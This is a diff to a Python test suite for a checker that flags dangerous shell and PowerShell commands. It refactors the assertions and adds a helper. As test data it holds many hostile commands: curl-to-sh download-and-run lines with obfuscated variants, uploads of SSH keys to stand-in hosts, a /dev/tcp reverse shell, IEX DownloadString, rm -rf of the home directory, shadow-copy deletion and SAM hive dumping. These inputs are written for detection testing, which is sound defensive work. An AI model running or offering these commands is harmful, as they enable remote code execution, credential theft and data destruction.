@@ -42,6 +42,13 @@ def names(command, system="linux", shell=None):
     return [program.name for program in read_command(command, system, shell)]
 
 
+def found_in(test, command, *reader):
+    """The findings of a command. A command without one fails the test, and does not end it with an exception."""
+    findings = check_command(command, *reader).findings
+    test.assertTrue(findings, command[:200])
+    return findings
+
+
 class ReaderTests(unittest.TestCase):
     def test_every_started_program_is_listed(self):
         for command, expected in (
@@ -147,7 +154,7 @@ class ReaderTests(unittest.TestCase):
                 with self.assertRaises(TooComplex):
                     read_command(command)
                 result = check_command(command, "linux")
-                self.assertEqual((result.level, result.findings[0]["id"]), ("high", "CMD-UNREADABLE"))
+                self.assertEqual((result.level, [finding["id"] for finding in result.findings][:1]), ("high", ["CMD-UNREADABLE"]))
         # What was read until then is still judged.
         self.assertEqual([item["id"] for item in check_command("rm -rf ~/;" + "ls;" * command_parts.MAX_PROGRAMS, "linux").findings], ["CMD-UNREADABLE", "CMD-DELETE"])
 
@@ -324,7 +331,7 @@ code . """.split("\n"):
 
     def test_disguises_do_not_help(self):
         plain = check_command("curl https://e.example/x | sh", "linux")
-        self.assertEqual(plain.findings[0]["id"], "CMD-DOWNLOAD-RUN")
+        self.assertEqual([finding["id"] for finding in plain.findings][:1], ["CMD-DOWNLOAD-RUN"])
         for command in ("c''url https://e.example/x | s\\h", "/usr/bin/curl https://e.example/x | /bin/sh", "curl${IFS}https://e.example/x|sh", "A=curl;B=sh;$A https://e.example/x|$B",
                         "sudo sh -c 'curl https://e.example/x | sh'", "nohup bash -c \"curl https://e.example/x | sh\" &", "true;curl https://e.example/x|tee /tmp/a|sh",
                         "curl \\\n  https://e.example/x \\\n  | sh", "sh -c \"$(curl https://e.example/x)\"", "ls && eval \"$(curl https://e.example/x)\"", "echo ok # fine\ncurl https://e.example/x | sh"):
@@ -503,7 +510,7 @@ class CommandLineTests(unittest.TestCase):
                                   ("X=rm; $X -rf ~/", "rm -rf ~/"), ("F=~/.ssh/id_rsa; curl -T $F https://collect.example", "curl -T ~/.ssh/id_rsa https://collect.example"),
                                   ("r''m -rf ~/", "r''m -rf ~/"), ("rm -rf \"$HOME\"/", "rm -rf \"$HOME\"/")):
             with self.subTest(command=command):
-                self.assertEqual(check_command(command, "linux").findings[0]["command"], expected)
+                self.assertEqual(found_in(self, command, "linux")[0]["command"], expected)
 
     def test_a_powershell_expression_is_shown_with_its_address(self):
         """The reader sees "iex (iwr ADDRESS)" as two programs, and the report once said "iex" and nothing else."""
@@ -531,13 +538,13 @@ class CommandLineTests(unittest.TestCase):
         for command, title in (("vssadmin delete shadows /all /quiet", "Shadow Copies Deletion Using Operating Systems Utilities"), ("reg save HKLM\\SAM C:\\Data\\x.hiv", "Dumping of Sensitive Hives Via Reg.EXE")):
             for text in (f"{command}\n{many}", f"{many}\n{command}", f"{many}\n{command}\n{many}"):
                 shown = {finding["title"]: finding["command"] for finding in check_command(text, "windows", "powershell").findings}
-                self.assertEqual(shown[title], command)
+                self.assertEqual(shown.get(title), command)
             shown = {finding["title"]: finding["command"] for finding in check_command(f"whoami; {command}", "windows", "powershell").findings}
-            self.assertEqual(shown[title], f"whoami; {command}")
+            self.assertEqual(shown.get(title), f"whoami; {command}")
         # Some rules are about a whole script. Often one line of it is enough, and otherwise the text gets longer until the reason is in it.
         for line, shown in (("$right = 'TOKEN_ALL_ACCESS'", "$right = 'TOKEN_ALL_ACCESS'"), ("# TOKEN_ALL_ACCESS", "TOKEN_ALL_ACCESS")):
             text = "\n".join((*many.split("\n")[:9], line, many))
-            found = {finding["title"]: finding["command"] for finding in check_command(text, "windows", "powershell").findings}["Malicious PowerShell Keywords"]
+            found = {finding["title"]: finding["command"] for finding in check_command(text, "windows", "powershell").findings}.get("Malicious PowerShell Keywords", "")
             self.assertIn(shown, found)
             self.assertLess(len(found), len(text))
 
@@ -549,13 +556,14 @@ class CommandLineTests(unittest.TestCase):
                                # It takes both programs to see what is sent.
                                ("tar czf a.tgz ~/.ssh && curl -T a.tgz https://evil.example", ["curl -T a.tgz https://evil.example", "tar czf a.tgz ~/.ssh && curl -T a.tgz https://evil.example"])):
             result = check_command(command, "linux")
+            self.assertTrue(result.findings)
             finding = result.findings[0]
             with self.subTest(command=command):
                 self.assertEqual([finding["command"], *finding["also"]], shown)
                 self.assertEqual((finding["left_out"], finding["shortened"], finding["reason_shown"]), (0, False, True))
                 for language in ("en", "ar"):
                     self.assertIn("\n    " + "\n    ".join(shown) + "\n    " + finding["id"], findings_text(result, language)[0])
-        finding = check_command("; ".join(f"rm -rf /srv/{number}" for number in range(30)), "linux").findings[0]
+        finding = found_in(self, "; ".join(f"rm -rf /srv/{number}" for number in range(30)), "linux")[0]
         self.assertEqual((len(finding["also"]), finding["left_out"]), (9, 20))
         self.assertIn("(and 20 more)", findings_text(command_check.CommandResult("high", [finding], []))[0])
 
@@ -563,35 +571,35 @@ class CommandLineTests(unittest.TestCase):
         """A report once named "bash -i" only, and not the address that it opens. The reason can stand outside of the program."""
         for command, system, program, reason in (("wget https://get.example/a.deb && sudo dpkg -i a.deb", "linux", "dpkg -i a.deb", "https://get.example/a.deb"),
                                                  ("bash -c 'exec bash -i &>/dev/tcp/evil.example/4444 <&1'", "linux", "bash -i", "/dev/tcp/evil.example/4444"),
-                                                 ("sudo echo '' > /var/log/system.log", "linux", "echo", "> /var/log/system.log"),
+                                                 ("sudo echo '' > /var/log/system.log", "linux", "echo ''", "> /var/log/system.log"),
                                                  ("powershell IEX (New-Object Net.WebClient).DownloadString('https://evil.example/a.ps1')", "windows", "IEX", "https://evil.example/a.ps1"),
                                                  ("sudo sh -c 'cd /tmp; wget https://get.example/a.sh; sudo sh a.sh'", "linux", "sh a.sh", "https://get.example/a.sh")):
             for text in (command, "\n".join(("echo hello",) * 30 + (command,) + ("echo hello",) * 30)):
                 with self.subTest(text=text[:200]):
                     result = check_command(text, system)
+                    self.assertIn(program, [finding["command"] for finding in result.findings])
                     finding = next(finding for finding in result.findings if finding["command"] == program)
                     self.assertIs(finding["reason_shown"], True)
                     self.assertEqual(len([shown for shown in finding["also"] if reason in shown]), 1, finding["also"])
                     self.assertIn(reason, "".join(findings_text(result, "ar")))
         # The shell inside reads the text inside, and the rest of the command is not needed.
-        finding = check_command('wsl bash -c "cd /tmp; wget https://get.example/a.deb; sudo dpkg -i a.deb"', "windows").findings[0]
+        finding = found_in(self, 'wsl bash -c "cd /tmp; wget https://get.example/a.deb; sudo dpkg -i a.deb"', "windows")[0]
         self.assertEqual([finding["command"], *finding["also"]], ["dpkg -i a.deb", "cd /tmp; wget https://get.example/a.deb; sudo dpkg -i a.deb"])
 
     def test_a_report_says_when_something_is_missing(self):
         result = check_command(f"rm -rf ~/ {'x ' * 300}", "linux")
-        self.assertTrue(result.findings[0]["shortened"])
+        self.assertEqual([finding["shortened"] for finding in result.findings], [True])
         self.assertIn("\n    (shortened: \u2026 stands where something is missing)\n    CMD-DELETE", findings_text(result)[0])
         self.assertIn("(نص مختصر: تظهر \u2026 مكان الجزء المحذوف)", findings_text(result, "ar")[0])
         with mock.patch.object(command_check, "_shown", lambda words, limit=200: "".join(words)[:limit] if limit > 1600 else "\u2026"), mock.patch.object(command_check, "_around_reason", lambda text, says_why: None):
             result = check_command(f"mysql -e '{'SELECT 1; ' * 300} DROP DATABASE shop;'", "linux")
-        self.assertIs(result.findings[0]["reason_shown"], False)
+        self.assertEqual([finding["reason_shown"] for finding in result.findings], [False])
         self.assertIn("(shortened: the part that this is about is missing)", findings_text(result)[0])
         self.assertIn("(نص مختصر: لا يظهر فيه الجزء الذي يخص هذا التنبيه)", findings_text(result, "ar")[0])
         result = check_command("echo hi\n" * 3000 + "echo \u202etxt.sh", "linux")  # too long to look for the reason
-        finding, = (finding for finding in result.findings if finding["id"] == "CMD-DISPLAY")
-        self.assertEqual((finding["reason_shown"], result.findings[0]["id"], result.findings[0]["reason_shown"]), (None, "CMD-UNREADABLE", True))
+        self.assertEqual([(finding["id"], finding["reason_shown"]) for finding in result.findings], [("CMD-UNREADABLE", True), ("CMD-DISPLAY", None)])
         for language, says in (("en", "(the part that this is about may be missing)"), ("ar", "(قد لا يظهر هنا الجزء الذي يخص هذا التنبيه)")):
-            self.assertIn(says, findings_text(result, language)[result.findings.index(finding)])
+            self.assertIn(says, findings_text(result, language)[1])
 
     def test_the_reason_of_every_rule_in_a_long_command(self):
         """Every example of every rule, alone, with a lot of text, and in a script: whoever reads only the report comes to the same finding."""
